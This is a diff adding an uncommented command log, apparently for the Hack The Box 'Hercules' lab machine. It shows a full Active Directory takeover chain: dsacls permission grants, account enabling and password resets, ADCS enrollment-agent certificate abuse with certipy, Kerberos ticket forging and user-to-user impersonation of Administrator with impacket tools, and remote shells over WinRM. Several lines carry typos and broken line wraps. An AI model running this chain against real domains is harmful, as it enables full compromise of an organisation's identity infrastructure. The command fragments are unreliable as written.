@@ -1,0 +1,79 @@
+dsacls "OU=Forest Migration,OU=DCHERCULES,DC=hercules,DC=htb" /G "HERCULES\AUDITOR:GA" /I:T
+
+
+Enable-ADAccount -Identity "CN=Fernando Rodriguez,OU=Forest Migration,OU=DCHERCULES,DC=hercules,DC=htb" -ErrorAction Silent
+lyContinue
+
+Set-ADAccountPassword -Identity "fernando.r" -NewPassword (ConvertTo-SecureString "Password678!" -AsPlainText -Force) -Rese
+t
+
+
+impacket-getTGT -dc-ip 10.10.xx0xx hercules.htb/fernando.r:Password678!
+
+certipy-ad req -k -upn fernando.r@hercules.htb -dc-ip 10.10.xx.xx -dc-host dc.hercules.htb -target DC.hercules.htb -ca CA-HERCULES -template EnrollmentAgentOffline -application-policies 'Client Authentication' -dcom
+
+
+certipy-ad req -k -upn Ashley.b@hercules.htb -dc-ip 10..10.xx.xx -dc-host dc.hercules.htb -target DC.hercules.htb -ca CA-HERCULES -template EnrollmentAgentOffline -application-policies 'Client Authentication' -dcom
+
+
+impacket-getTGT -dc-ip 10.10.xx.xx hercules.htb/fernando.r:Password678!
+
+
+KRB5CCNAME=fernando.r.ccache certipy req -u "fernando.r@hercules.htb" -k -no-pass -dc-ip "10.10.xx.xx" -dc-host dc.hercules.htb -target "dc.hercules.htb" -ca 'CA-HERCULES' -template "User" -pfx fernando.r.pfx -on-behalf-of "hercules\ashley.b" -dcom
+
+ertipy-ad auth \
+  -pfx ashley.b.pfx \
+  -username ashley.b \
+  -domain hercules.htb \
+  -dc-ip 10.10.xx.xx
+
+export KRB5CCNAME=ashley.b.ccache
+
+python3 evil_winrmexec.py -ssl -port 5986 -k -no-pass hercules.htb/ashley.b@dc.hercules.htb
+
+dsacls "OU=Forest Migration,OU=DCHERCULES,DC=hercules,DC=htb" /G "HERCULES\IT Support:GA" /I:T (Auditor Shell)
+
+PS C:\Users\ashley.b\desktop> ./aCleanup.ps1
+
+
+iis_administrator
+
+dsacls "OU=Forest Migration,OU=DCHERCULES,DC=hercules,DC=htb" /G "HERCULES\IT Support:GA" /I:T
+
+Enable-ADAccount -Identity "CN=iis_administrator,OU=Forest Migration,OU=DCHERCULES,DC=hercules,DC=htb" -ErrorAction SilentlyContinue
+
+Set-ADAccountPassword -Identity "iis_administrator" -NewPassword (ConvertTo-SecureString "Password123!" -AsPlainText -Force) -Reset
+
+
+impacket-getTGT hercules.htb/'iis_administrator':'Password123!' -dc-ip 10.10.xx.xx
+
+
+nthash=$(pypykatz crypto nt 'Password123!' | tr -d ' \n\r')
+
+
+getTGT.py -hashes :2b576acbe6bcfda7294d6bd18041b8fe 'hercules.htb/iis_webserver$' -dc-ip 10.10.xx.xx
+
+describeTicket.py 'iis_webserver$.ccache' | grep 'Ticket Session Key'
+/usr/local/lib/python3.13/dist-packages/impacket/version.py:12: UserWarning: pkg_resources is deprecated as an API. See https://setuptools.pypa.io/en/latest/pkg_resources.html. The pkg_resources package is slated for removal as early as 2025-11-30. Refrain from using this package or pin to Setuptools<81.
+  import pkg_resources
+[*] Ticket Session Key            : 6e15a2c2a36b5c1b6437b019c49039fd
+
+unset KRB5CCNAME
+
+
+changepasswd.py -newhashes :6e15a2c2a36b5c1b6437b019c49039fd 'hercules.htb'/'iis_webserver$':'Password123!'@'dc.hercules.htb' -k
+
+
+export KRB5CCNAME=iis_webserver\$.ccache
+
+getST.py -u2u -impersonate "Administrator" -spn "cifs/dc.hercules.htb" -k -no-pass 'hercules.htb'/'iis_webserver$'
+
+export KRB5CCNAME=Administrator@cifs_dc.hercules.htb@HERCULES.HTB.ccache
+
+python3 evil_winrmexec.py -ssl -port 5986 -k -no-pass dc.hercules.htb
+
+
+
+
+
+
